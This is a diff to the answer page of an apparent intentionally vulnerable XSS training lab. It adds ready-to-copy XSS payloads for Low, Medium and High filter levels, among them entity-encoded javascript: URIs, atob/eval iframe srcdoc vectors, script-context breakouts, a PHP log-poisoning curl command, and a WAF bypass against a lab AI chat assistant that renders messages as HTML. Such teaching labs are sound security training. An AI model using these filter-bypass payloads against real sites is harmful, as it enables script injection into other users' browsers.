@@ -53,6 +53,14 @@ $rows = [
     ["News (LFI → log poisoning)", '<code>include("pages/".$_GET["page"].".php")</code> escapes <code>pages/</code>', "lfi",
      "UA: &lt;?php echo '&lt;script&gt;alert(1)&lt;/script&gt;'; ?&gt;",
      "curl -A \"<?php echo '<script>alert(1)</script>'; ?>\" -X POST " . $base . "/ua.php\n# then open " . $base . "/page.php?" . http_build_query(["page" => "../visitors.log"])],
+
+    ["Live suggestions", "The query is placed inside an inline <code>&lt;script&gt;</code>; <code>&lt;/script&gt;</code> ends it regardless of JS quoting", "get",
+     '";alert(1);//  ·  </script><script>alert(1)</script>',
+     $base . "/script.php?" . http_build_query(["q" => '";alert(1);//', "level" => "low"])],
+
+    ["Nova Assistant (max WAF)", "The assistant renders the shopper's message as trusted HTML; the hardest WAF inspects bytes, the browser decodes entities", "ai",
+     '<iframe src=javas&#99;ript:parent[&apos;ale&apos;+&apos;rt&apos;](1)>',
+     "curl -s -c c.txt -b c.txt -X POST --data-urlencode " . escapeshellarg('msg=<iframe src=javas&#99;ript:parent[&apos;ale&apos;+&apos;rt&apos;](1)>') . " " . $base . "/chat.php\n# then open " . $base . "/chat.php"],
 ];
 
 page_top("Answers", "php-answers", "answers");
@@ -60,6 +68,52 @@ page_top("Answers", "php-answers", "answers");
 <h1 style="margin-top:0">Answers — every page, URL and payload</h1>
 <p class="lead">Click <b>📋 URL</b> to copy a ready-to-open URL or command. Query payloads
   are percent-encoded so <code>&amp;</code>, quotes and entities survive the clipboard.</p>
+
+<div class="panel" style="margin-top:18px;padding:0;overflow:auto">
+  <table>
+    <thead><tr><th style="width:190px">Stageable page</th><th>Low</th><th>Medium</th><th>High</th></tr></thead>
+    <tbody>
+      <?php
+      $ladder = [
+          ["Legacy search", "echo.php?q=",
+           "<img src=x onerror=alert(1)>", "<img src=x onerror=confirm(1)>",
+           '<iframe srcdoc="&lt;script&gt;parent.eval(atob(\'YWxlcnQoMSk=\'))&lt;/script&gt;">'],
+          ["Product reviews", "sanitize.php?msg=",
+           "<script>alert(1)</script>", "<img src=x onerror=confirm(1)>",
+           '<iframe srcdoc="&lt;script&gt;parent.eval(atob(\'YWxlcnQoMSk=\'))&lt;/script&gt;">'],
+          ["Comment box", "strip_tags.php?msg=",
+           "<img src=x onerror=alert(1)>", "<svg/onload=confirm(1)>",
+           '<iframe srcdoc="&lt;script&gt;parent.eval(atob(\'YWxlcnQoMSk=\'))&lt;/script&gt;">'],
+          ["Contact support", "request.php?note=",
+           "<img src=x onerror=alert(1)>", "<img src=x onerror=confirm(1)>",
+           '<iframe srcdoc="&lt;script&gt;parent.eval(atob(\'YWxlcnQoMSk=\'))&lt;/script&gt;">'],
+          ["Activate account", "handler.php?msg=",
+           "alert(1)", "confirm(1)", "&#97;lert(1)"],
+          ["Live suggestions", "script.php?q=",
+           '";alert(1);//', '</script><img src=x onerror=confirm(1)>',
+           '</script><iframe srcdoc=&lt;script&gt;parent[&apos;ale&apos;+&apos;rt&apos;](1)&lt;/script&gt;>'],
+      ];
+      foreach ($ladder as $r):
+      ?>
+      <tr>
+        <td><b><?php echo e($r[0]); ?></b><br>
+          <code style="font-size:11px"><?php echo e($r[1]); ?></code></td>
+        <?php foreach ([1, 2, 3] as $k): ?>
+        <td>
+          <code style="display:block;white-space:pre-wrap;margin-bottom:5px"><?php echo e($r[$k]); ?></code>
+          <a class="ch-alt" href="<?php echo e($base . "/" . $r[1] . urlencode($r[$k]) . "&level=" . LAB_LEVELS[$k - 1]); ?>">Open <?php echo e(lab_level_label(LAB_LEVELS[$k - 1])); ?> →</a>
+        </td>
+        <?php endforeach; ?>
+      </tr>
+      <?php endforeach; ?>
+    </tbody>
+  </table>
+</div>
+<p class="note">Every storefront page follows the selected <b>Low / Medium / High</b> level
+  (also on the <a href="lab.php">dashboard</a>): Low is the legacy bug, Medium blocks tags and
+  JS URIs, High also strips <code>on*=</code> handlers and the dialog words — but never
+  decodes HTML entities, so the <code>srcdoc</code> vector still reaches the browser.
+  Technique pages (PHP_SELF, the ENT_COMPAT attribute, LFI) are single-stage.</p>
 
 <div class="panel" style="margin-top:18px;padding:0;overflow:auto">
   <table>
